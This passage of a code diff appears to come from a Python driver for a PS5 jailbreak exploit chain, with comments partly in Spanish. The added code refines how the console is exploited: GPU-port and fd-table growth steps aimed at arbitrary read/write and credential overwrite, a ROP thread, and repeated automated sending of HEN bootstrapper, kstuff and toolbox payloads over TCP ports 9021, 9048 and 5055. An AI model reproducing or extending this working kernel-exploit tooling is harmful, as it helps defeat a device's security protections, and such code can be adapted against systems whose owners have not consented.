+                                or 'already starting' in txt):
+                            lnc_init_fail['v'] = True
+                            lnc_ea['v'] = True
             except socket.timeout:
                 if port_open(9048):
                     log('[AUTO-HEN] TCP 9048 opened')
@@ -4677,7 +5403,14 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
     if not port_open(9021):
         log('[AUTO-HEN] TCP 9021 did not open')
         return False
+    # R11bw: NO fixed boot-settle sleep.  socksrv :9021 is ephemeral; in
+    # moto-88 the 12s wait let it close (WinError 10061 on bootstrapper
+    # send, recovery 9021 down).  Send immediately once 9021 opened; the
+    # boot-state problem is handled by R11bv target selection (eboot.bin ->
+    # SceRemotePlay) and LNC EALREADY recovery below.  proc_names/proc_count
+    # are kept in the signature for callers/diagnostics only.
     kstuff_ok = False
+    hen_sent_at = time.time()
     if port_open(9048):
         log('[AUTO-HEN] 9048 already open; HEN already running')
         kstuff_ok = True
@@ -4686,10 +5419,51 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
             kstuff_ok = True
         else:
             kstuff_ok = send_kstuff_once('pre-HEN ')
-        try:
-            send_boot_once()
-        except Exception as e:
-            log(f'[AUTO-HEN] bootstrapper send failed: {e}')
+        # R11ci: early-LNC retry OFF por defecto (contraproducente: cada
+        # arranque fallido del bootstrapper cierra 9021 y sube boot_state).
+        # Solo se activa con MOTO_HEN_EARLY_LNC_RETRY=1.
+        early_retry = (os.environ.get('MOTO_HEN_EARLY_LNC_RETRY', '0')
+                       .strip().lower() in ('1', 'true', 'yes', 'on'))
+        hen_sent_at = time.time()
+        if not early_retry:
+            try:
+                send_boot_once()
+            except Exception as e:
+                log(f'[AUTO-HEN] bootstrapper send failed: {e}')
+        else:
+            try:
+                max_tries = int(os.environ.get('MOTO_HEN_LNC_RETRIES', '8'))
+            except Exception:
+                max_tries = 8
+            if max_tries < 1:
+                max_tries = 1
+            try:
+                retry_sleep = float(os.environ.get(
+                    'MOTO_HEN_LNC_RETRY_SLEEP', '0.8'))
+            except Exception:
+                retry_sleep = 0.8
+            attempt = 0
+            while True:
+                attempt += 1
+                hen_sent_at = time.time()
+                lnc_ea['v'] = False
+                lnc_init_fail['v'] = False
+                try:
+                    send_boot_once('' if attempt == 1 else
+                                   f'early-LNC retry {attempt}/{max_tries}: ')
+                except Exception as e:
+                    log(f'[AUTO-HEN] bootstrapper send failed: {e}')
+                    break
+                if port_open(9048) or port_open(5055):
+                    break
+                if (lnc_init_fail['v'] and attempt < max_tries
+                        and port_open(9021)):
+                    log('[AUTO-HEN] HEN early LNC init fail (boot aun no '
+                        f'listo) -> reintento {attempt + 1}/{max_tries} en '
+                        f'{retry_sleep:.1f}s')
+                    time.sleep(retry_sleep)
+                    continue
+                break
 
     # wait health shellui:true
     def fetch_health():
@@ -4726,7 +5500,47 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
             return True, '5055 data'
         return False, '9048/5055 down'
 
-    hen_ok = wait_shellui(45)
+    # R11cd: estado de servicios HEN via util API (/api/v1/console, Authed
+    # abierto sin PIN).  services.daemon=false con util vivo => arranque HEN
+    # en modo recovery (boot-safety: daemon no lanzado, shellui nunca true).
+    def fetch_console_status():
+        try:
+            with urllib.request.urlopen(
+                    f'http://{ps5_ip}:5055/api/v1/console',
+                    timeout=0.8) as r:
+                j = json.load(r)
+            d = j.get('data') if isinstance(j, dict) else None
+            if isinstance(d, dict):
+                return d
+        except Exception:
+            pass
+        return None
+
+    def services_info():
+        d = fetch_console_status()
+        if not isinstance(d, dict):
+            return None
+        sv = d.get('services')
+        if not isinstance(sv, dict):
+            return None
+        game = d.get('game')
+        gid = game.get('title_id') if isinstance(game, dict) else None
+        return {'daemon': bool(sv.get('daemon')),
+                'kstuff': bool(sv.get('kstuff')),
+                'toolbox': bool(sv.get('toolbox')), 'game': gid}
+
+    wait_health = 6 if lnc_ea['v'] else 45
+    if lnc_ea['v']:
+        log(f'[AUTO-HEN] LNC EALREADY seen; short health wait then recovery '
+            f'(boot procs={binfo["procs"]} settled={binfo["settled"]})')
+        if binfo['settled']:
+            log('[AUTO-HEN] EALREADY con boot asentado: revisar target/estado '
+                'del proceso; no es fase de arranque')
+        else:
+            log('[AUTO-HEN] EALREADY en boot intermedio (<full): fase de '
+                'arranque; siguiente carga: esperar consola asentada en XMB '
+                '(~40-60s) antes de Test Connection')
+    hen_ok = wait_shellui(wait_health)
     if not hen_ok:
         # R11ba: never re-send the bootstrapper while HEN is alive (double
         # init risk: LNC EALREADY).  Alive -> toolbox reset only; gone ->
@@ -4734,10 +5548,60 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
         log('[AUTO-HEN] shellui still false; recovery: check HEN alive '
             'before any resend')
         boot_resends = 0
+        level_retry_done = False
+        try:
+            bootguard_wait = float(os.environ.get('MOTO_BOOTGUARD_WAIT', '135'))
+        except Exception:
+            bootguard_wait = 135.0
         for attempt in range(1, 3):
             time.sleep(3)
             alive, why = hen_alive()
             if alive:
+                daemon_up = port_open(9048)
+                svc = services_info()
+                log('[AUTO-HEN] HEN services: '
+                    + (f'daemon={svc["daemon"]} kstuff={svc["kstuff"]} '
+                       f'toolbox={svc["toolbox"]} game={svc["game"]} '
+                       if svc else 'svc=N/A ')
+                    + f'port9048={daemon_up}')
+                if svc is not None and not svc['daemon'] and not daemon_up:
+                    # R11cd: HEN arranco en nivel cautious/recovery (boot
+                    # safety): daemon NO lanzado -> shellui imposible.  El
+                    # nivel baja 1 al relanzar bootstrapper en el MISMO boot
+                    # una vez que util marco el start "running" (>=90s tras
+                    # bootstrap done).  Recovery(3)->minimal(2) lanza daemon.
+                    if not level_retry_done:
+                        level_retry_done = True
+                        log('[AUTO-HEN] HEN sin daemon (services.daemon=false, '
+                            '9048 down): arranque HEN en modo recovery '
+                            '(boot-safety); toolbox no aplica; esperando '
+                            f'running mark (~{bootguard_wait:.0f}s desde envio) '
+                            'y relanzando bootstrapper')
+                        wait_until = hen_sent_at + bootguard_wait
+                        while time.time() < wait_until:
+                            left = wait_until - time.time()
+                            if wait_shellui(max(1.0, min(5.0, left))):
+                                hen_ok = True
+                                break
+                        if hen_ok:
+                            break
+                        if boot_resends < 1 and port_open(9021):
+                            boot_resends += 1
+                            log('[AUTO-HEN] boot resend same-boot '
+                                '(level-1 -> daemon): '
+                                f'elapsed={time.time() - hen_sent_at:.0f}s')
+                            try:
+                                send_boot_once('bootguard retry 1: ')
+                            except Exception as e:
+                                log('[AUTO-HEN] bootguard bootstrapper '
+                                    f'resend failed: {e}')
+                            hen_ok = wait_shellui(55)
+                            if hen_ok:
+                                break
+                        else:
+                            log('[AUTO-HEN] 9021 not accepting; cannot resend '
+                                'bootstrapper')
+                    break
                 log(f'[AUTO-HEN] HEN alive ({why}) but shellui false -> '
                     'toolbox reset (no bootstrapper resend)')
                 if send_toolbox_once(f'post-shellui retry {attempt}: '):
@@ -4749,6 +5613,15 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
                         'alive; not resending bootstrapper')
             else:
                 if boot_resends < 1:
+                    # R11bv: wait for socksrv 9021 to accept again (boot
+                    # settle / LNC recovery) before resending.
+                    t_wait = time.time() + 15
+                    while time.time() < t_wait and not port_open(9021):
+                        time.sleep(0.5)
+                    if not port_open(9021):
+                        log('[AUTO-HEN] 9021 not accepting; cannot resend '
+                            'bootstrapper')
+                        break
                     boot_resends += 1
                     log(f'[AUTO-HEN] HEN gone ({why}) -> resend '
                         'bootstrapper once')
@@ -4861,6 +5734,8 @@ def run_uma_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
 
 def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
     """Experimental: R0-R2 + donor free + escalating fd-table growth retries."""
+    global LAST_TRANSPORT_VERDICT
+    LAST_TRANSPORT_VERDICT = None
     p = GpuPort(conn, N, LC, LK, BUF_ADDR, recv_n)
     if not p.init_session():
         return
@@ -4872,8 +5747,13 @@ def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
             p.run_growth_experiment()
         except Exception as e:
             import traceback
+            v = classify_send_exception(e)
+            if v:
+                LAST_TRANSPORT_VERDICT = v
+                print(f'    grow full: transport verdict: {v}')
             print(f'    grow full: experiment exception: {e}')
             traceback.print_exc()
+    post_ok = False
     if p.q.get('growthArwOk') and p.q.get('credOk'):
         print('    grow full: starting post phases')
         try:
@@ -4881,10 +5761,49 @@ def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
             print(f'    grow full: post_phases returned {post_ok}')
         except Exception as e:
             import traceback
+            post_ok = False
+            v = classify_send_exception(e)
+            if v:
+                LAST_TRANSPORT_VERDICT = v
+                print(f'    grow full: transport verdict: {v}')
             print(f'    grow full: post phases exception: {e}')
             traceback.print_exc()
     else:
         print('    grow full: no exploitReady/credOk; skipping post phases')
+    # R11bx: post phases fallaron (payload muerto o payloadout!=0): sondear
+    # desde PC los listeners para saber hasta donde llego el payload.
+    if ps5_ip and not post_ok:
+        try:
+            probe_post_death(ps5_ip, log=print)
+        except Exception as e:
+            print(f'    [SONDA] post-fallo probe failed: {e}')
+    # R11cf: sin espera pre-call; payload call inmediato y early-LNC retry
+    # dentro de auto_send_hen.  Aqui NO se re-invoca main (moto-93b).
+    # R11bl: only auto-HEN after post phases completed; skip on aborted/dead console.
+    if post_ok and p.q.get('verifyOk') and p.q.get('jxOk'):
+        # R11cj: red de seguridad post-payload-call: si full<4 -> NO enviar
+        # HEN (heartbeats 0.25s max 4s); si canal muerto/timeout -> C' sin
+        # bootstrapper (no sube boot_state R11cd).
+        send_hen = True
+        gate_fn = getattr(p, 'postcall_boot_gate', None)
+        if gate_fn is not None:
+            try:
+                send_hen = bool(gate_fn())
+            except Exception as e:
+                print(f"    post-call: gate exception {e}; "
+                      "NO ENVIO HEN (clase C')")
+                send_hen = False
+        if send_hen:
+            try:
+                auto_send_hen(
+                    ps5_ip,
+                    proc_names=(p.q.get('bootProbeNames')
+                                or p.q.get('payloadNames')),
+                    proc_count=(p.q.get('bootProbeProcs')
+                                if p.q.get('bootProbeNames')
+                                else p.q.get('payloadProcCount')))
+            except Exception as e:
+                print(f'    grow full: auto_send_hen failed: {e}')
     try:
         which = p.cur_stage
         sa = p.stage_addr(which)
@@ -4892,9 +5811,8 @@ def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
         conn.sendall(halt.ljust(STAGE_SIZE, b'\x00'))
         print('    grow full: ROP thread parked')
     except Exception as e:
+        v = classify_send_exception(e)
+        if v:
+            LAST_TRANSPORT_VERDICT = v
+            print(f'    grow full: transport verdict: {v}')
         print(f'    grow full: halt send failed: {e}')
-    if p.q.get('verifyOk') and p.q.get('jxOk'):
-        try:
-            auto_send_hen(ps5_ip)
-        except Exception as e:
-            print(f'    grow full: auto_send_hen failed: {e}')
